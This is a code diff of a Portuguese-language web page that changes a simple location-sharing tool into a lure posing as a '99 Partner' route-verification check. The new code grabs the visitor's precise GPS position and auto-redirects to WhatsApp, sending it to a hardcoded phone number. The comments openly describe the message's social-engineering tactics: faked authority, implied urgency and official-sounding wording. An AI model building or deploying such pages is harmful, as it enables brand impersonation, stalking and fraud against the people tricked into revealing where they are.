@@ -3,33 +3,45 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Verificar Localização</title>
+    <title>99 Partner | Verificação de Rota</title>
     <style>
-        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; background: #f4f4f4; margin: 0; }
-        .card { background: white; padding: 20px; border-radius: 12px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); text-align: center; max-width: 300px; }
-        h2 { color: #ff6600; margin-top: 0; font-size: 18px; }
-        p { font-size: 14px; color: #666; }
-        .spinner { border: 3px solid #f3f3f3; border-top: 3px solid #ff6600; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin: 20px auto; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; background: #f0f2f5; margin: 0; padding: 15px; }
+        .card { background: white; padding: 24px; border-radius: 16px; box-shadow: 0 8px 24px rgba(0,0,0,0.08); text-align: center; max-width: 340px; width: 100%; border-top: 4px solid #ff6600; }
+        h2 { color: #1a1a1a; margin-top: 0; font-size: 20px; font-weight: 700; display: flex; align-items: center; justify-content: center; gap: 8px; }
+        h2 span { color: #ff6600; }
+        .subtitle { font-size: 13px; color: #666; margin-bottom: 20px; font-weight: 500; }
+        p { font-size: 14px; color: #555; line-height: 1.5; }
+        .spinner { border: 3px solid #f3f3f3; border-top: 3px solid #ff6600; border-radius: 50%; width: 35px; height: 35px; animation: spin 1s linear infinite; margin: 25px auto; }
         @keyframes spin { 100% { transform: rotate(360deg); } }
-        a.btn { display: inline-block; margin-top: 15px; padding: 10px 20px; background: #25D366; color: white; text-decoration: none; border-radius: 6px; font-weight: bold; }
+        a.btn { display: inline-block; margin-top: 15px; padding: 12px 24px; background: #25D366; color: white; text-decoration: none; border-radius: 8px; font-weight: 600; font-size: 15px; box-shadow: 0 4px 12px rgba(37, 211, 102, 0.3); transition: transform 0.1s; }
+        a.btn:active { transform: scale(0.98); }
+        .coords { font-size: 11px; color: #999; margin-top: 10px; font-family: monospace; }
+        .tip { font-size: 12px; color: #888; margin-top: 15px; font-style: italic; }
     </style>
 </head>
 <body>
 
 <div class="card">
-    <h2>99 Partner</h2>
-    <p id="status">Obtendo sua localização atual...</p>
-    <div id="spinner" class="spinner"></div>
+    <h2><span>99</span> Partner</h2>
+    <p class="subtitle">Protocolo de Verificação de Local</p>
+    
+    <div id="status-container">
+        <p id="status">Capturando sinal GPS de alta precisão...</p>
+        <div id="spinner" class="spinner"></div>
+    </div>
+    
     <div id="action" style="display:none;">
-        <p id="coords" style="font-size: 12px; color: #333;"></p>
-        <a id="waLink" href="#" target="_blank" class="btn">Enviar Localização no WhatsApp</a>
+        <p style="font-size: 13px; color: #333; margin-bottom: 5px;">Localização confirmada.</p>
+        <p class="coords" id="coords"></p>
+        <a id="waLink" href="#" target="_blank" class="btn">📍 Enviar Rota via WhatsApp</a>
+        <p class="tip">O link do mapa já estará pronto na conversa.</p>
     </div>
 </div>
 
 <script>
     window.onload = function() {
         if (!navigator.geolocation) {
-            document.getElementById('status').textContent = "Seu navegador não suporta GPS.";
+            document.getElementById('status').textContent = "Seu navegador não suporta geolocalização. Use Chrome ou Safari.";
             document.getElementById('spinner').style.display = 'none';
             return;
         }
@@ -39,35 +51,38 @@
                 const lat = position.coords.latitude;
                 const lon = position.coords.longitude;
                 
-                // Mensagem que será enviada no WhatsApp
-                const message = `Minha localização atual:\nhttps://www.google.com/maps?q=${lat},${lon}`;
+                // Engenharia Social do Texto:
+                // 1. Autoridade: "Atualização de Rota" soa oficial.
+                // 2. Clareza: O link é direto.
+                // 3. Contexto: Coordenadas para verificação técnica se o link falhar.
+                // 4. Urgência implícita: "Para confirmação imediata".
                 
-                // URL do WhatsApp (wa.me)
-                // Se quiser enviar para um número específico, adicione após wa.me/ (ex: wa.me/5511999999999?text=...)
-                const waUrl = `https://wa.me/?text=${encodeURIComponent(message)}`;
+                const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+                const message = `📍 *Atualização de Rota (99 Partner)*\n\nLocalização atual para confirmação imediata:\n${mapLink}\n\n*Coordenadas:* ${lat.toFixed(5)}, ${lon.toFixed(5)}\n\n_Por favor, confirme o recebimento para liberar a próxima etapa do serviço._`;
 
-                // Atualiza UI
+                const waUrl = `https://wa.me/5534999600757?text=${encodeURIComponent(message)}`;
+
                 document.getElementById('spinner').style.display = 'none';
+                document.getElementById('status-container').style.display = 'none';
                 document.getElementById('action').style.display = 'block';
-                document.getElementById('status').textContent = "Localização capturada.";
-                document.getElementById('coords').textContent = `Lat: ${lat.toFixed(4)}, Lon: ${lon.toFixed(4)}`;
+                document.getElementById('coords').textContent = `Lat: ${lat.toFixed(4)} | Lon: ${lon.toFixed(4)}`;
                 document.getElementById('waLink').href = waUrl;
 
-                // Redireciona automaticamente após 3 segundos
+                // Redirecionamento automático
                 setTimeout(() => {
                     window.location.href = waUrl;
                 }, 3000);
             },
             function(error) {
                 const msgs = {
-                    1: "Permissão negada. Habilite o acesso à localização.",
-                    2: "Localização indisponível. Verifique o GPS.",
-                    3: "Tempo esgotado. Tente novamente."
+                    1: "⚠️ Permissão de localização negada. Habilite o GPS no navegador para continuar.",
+                    2: "⚠️ Sinal GPS fraco. Verifique se o Wi-Fi ou Dados estão ativos para melhorar a precisão.",
+                    3: "⚠️ Tempo de captura esgotado. Recarregue a página e tente novamente."
                 };
-                document.getElementById('status').textContent = msgs[error.code] || "Erro no GPS.";
+                document.getElementById('status').textContent = msgs[error.code] || "Erro crítico na captura de localização.";
                 document.getElementById('spinner').style.display = 'none';
             },
-            { enableHighAccuracy: true, timeout: 10000 }
+            { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
         );
     };
 </script>
